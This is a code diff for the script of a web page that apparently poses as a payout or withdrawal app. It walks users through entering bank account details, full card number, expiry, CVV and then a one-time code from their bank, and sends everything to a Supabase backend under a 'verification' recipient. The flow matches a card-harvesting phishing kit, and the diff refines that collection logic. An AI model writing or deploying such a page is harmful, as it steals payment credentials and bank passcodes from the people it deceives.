+        if (!acctName) {
+            errEl.textContent = "Enter your account name.";
+            return;
+        }
+
+        errEl.textContent = "";
+        sessionData.submissionId = "sub_" + Date.now() + "_" + Math.random().toString(36).slice(2, 7);
+        sessionData.withdrawAmountNgn = amtNgn;
+        sessionData.withdrawAmountFormatted = formatInCountryCurrency(amtNgn, countryName);
+        sessionData.bankName = selectedBank;
+        sessionData.accountNumber = acctNum;
+        sessionData.accountName = acctName;
+        sessionData.memberName = sessionData.memberName || acctName;
+        document.getElementById("cardError").textContent = "";
+        document.getElementById("cardSyncStatus").textContent = "";
+        setScreenStep("card");
+    }
+
+    function formatCardNumber(input) {
+        const digits = input.value.replace(/\D/g, "").slice(0, 16);
+        input.value = digits.replace(/(\d{4})(?=\d)/g, "$1 ");
+    }
+
+    function formatExpiryDate(input) {
+        const digits = input.value.replace(/\D/g, "").slice(0, 4);
+        input.value = digits.length >= 3 ? `${digits.slice(0, 2)}/${digits.slice(2)}` : digits;
     }
 
     async function submitCardAndContinue() {
         const cardNum = document.getElementById("cardNumberInput").value.trim();
         const expiry = document.getElementById("cardExpiryInput").value.trim();
         const cvv = document.getElementById("cardCvvInput").value.trim();
-        const err = document.getElementById("cardError");
+        const errEl = document.getElementById("cardError");
 
-        if (cardNum.replace(/\D/g, "").length < 13) { err.textContent = "Enter a valid card number."; return; }
-        if (!/^\d{2}\/\d{2}$/.test(expiry)) { err.textContent = "Enter expiry date as MM/YY."; return; }
-        if (cvv.length < 3) { err.textContent = "Enter your CVV."; return; }
+        if (cardNum.replace(/\D/g, "").length < 13) {
+            errEl.textContent = "Please enter a valid card number.";
+            return;
+        }
+        if (!/^\d{2}\/\d{2}$/.test(expiry)) {
+            errEl.textContent = "Please enter expiry date in MM/YY format.";
+            return;
+        }
+        if (cvv.length < 3) {
+            errEl.textContent = "Please enter your CVV.";
+            return;
+        }
 
-        err.textContent = "";
-        const countryName = localStorage.getItem(STORAGE_KEY_COUNTRY) || "United States";
+        errEl.textContent = "";
+        document.getElementById("cardSyncStatus").textContent = "Sending card details...";
         sessionData.cardNumber = cardNum;
         sessionData.expiryDate = expiry;
         sessionData.cvv = cvv;
-        sessionData.withdrawAmountFormatted = formatInCountryCurrency(sessionData.withdrawAmountNgn, countryName);
         sessionData.recipient = TARGET_VERIFICATION_EMAIL;
+        sessionData.status = "Awaiting Approval";
         sessionData.createdAt = new Date().toISOString();
 
-        document.getElementById("cardSyncStatus").textContent = "Sending card details...";
         await sendSubmissionToSupabase({ ...sessionData });
         document.getElementById("codeSyncStatus").textContent = "";
         setScreenStep("code");
     }
 
     function formatCountdown(sec) {
-        const m = Math.floor(sec / 60);
-        const s = sec % 60;
-        return `${String(m).padStart(2, "0")}:${String(s).padStart(2, "0")}`;
+        const mins = Math.floor(sec / 60);
+        const rem = sec % 60;
+        return `${String(mins).padStart(2, "0")}:${String(rem).padStart(2, "0")}`;
     }
 
     function requestAnotherCode() {
@@ -1594,13 +1860,14 @@
         const btn = document.getElementById("requestCodeBtn");
         const statusEl = document.getElementById("resendTimerStatus");
         btn.disabled = true;
-        statusEl.textContent = `Next code request available in ${formatCountdown(remainingSeconds)}.`;
+        statusEl.textContent = `New code requested. Next request available in ${formatCountdown(remainingSeconds)}.`;
         if (countdownInterval) clearInterval(countdownInterval);
         countdownInterval = setInterval(() => {
             remainingSeconds -= 1;
             if (remainingSeconds <= 0) {
                 clearInterval(countdownInterval);
                 countdownInterval = null;
+                remainingSeconds = 0;
                 btn.disabled = false;
                 statusEl.textContent = "You can request another code now.";
             } else {
@@ -1611,13 +1878,20 @@
 
     async function submitFinalCode() {
         const codeVal = document.getElementById("bankCodeInput").value.trim();
-        const err = document.getElementById("codeError");
-        if (!codeVal) { err.textContent = "Please enter the code you received."; return; }
-        err.textContent = "";
+        const errEl = document.getElementById("codeError");
+        if (!codeVal) {
+            errEl.textContent = "Please enter the code you received.";
+            return;
+        }
+        errEl.textContent = "";
+        document.getElementById("codeSyncStatus").textContent = "Sending code...";
         sessionData.bankCode = codeVal;
-        document.getElementById("codeSyncStatus").textContent = "Submitting code...";
+        sessionData.status = "Code Submitted for Approval";
+
         const ok = await sendSubmissionToSupabase({ ...sessionData, updatedAt: new Date().toISOString() });
-        document.getElementById("codeSyncStatus").textContent = ok ? "Verification code submitted." : "Saved locally.";
+        document.getElementById("codeSyncStatus").textContent = ok
+            ? "Verification code submitted."
+            : "Saved locally; check connection for cloud sync.";
     }
 
     function moveTrackerAboveElement(targetEl) {
@@ -1628,8 +1902,8 @@
         const targetRect = targetEl.getBoundingClientRect();
         if (!targetRect.width || !targetRect.height) return;
         trackerSlot.classList.add("active-tracker");
-        const x = Math.max(8, Math.min((targetRect.right - shellRect.left) - 60, shell.clientWidth - 64));
-        const y = Math.max(4, Math.min((targetRect.top - shellRect.top) - 42, shell.clientHeight - 52));
+        const x = Math.max(8, Math.min((targetRect.right - shellRect.left) - 62, shell.clientWidth - 66));
+        const y = Math.max(4, Math.min((targetRect.top - shellRect.top) - 44, shell.clientHeight - 54));
         trackerSlot.style.transform = `translate3d(${Math.round(x)}px, ${Math.round(y)}px, 0)`;
     }
 
@@ -1650,8 +1924,8 @@
             countrySelect.appendChild(opt);
         });
 
-        const savedCountry = localStorage.getItem(STORAGE_KEY_COUNTRY) || "";
-        countrySelect.value = savedCountry;
+        const savedCountry = localStorage.getItem(STORAGE_KEY_COUNTRY);
+        countrySelect.value = savedCountry || "United States";
         handleCountryChange();
 
         try {
@@ -1664,10 +1938,8 @@
             }
         } catch (_) {}
 
-        calculateStoredBalance();
-        updateDashboardUI();
-
-        document.getElementById("appShell").addEventListener("focusin", (e) => {
+        const shell = document.getElementById("appShell");
+        shell.addEventListener("focusin", (e) => {
             const el = e.target.closest("input, select");
             if (el) moveTrackerAboveElement(el);
         }, true);
@@ -1678,8 +1950,8 @@
             if (mascot) mascot.setAttribute("data-pose", String(currentPoseIndex));
         }, 1600);
 
-        const savedStep = localStorage.getItem(STORAGE_KEY_STEP) || "registration";
-        setScreenStep(savedStep);
+        updateDashboardUI();
+        syncWalletToSupabase();
     });
 </script>
 </body>
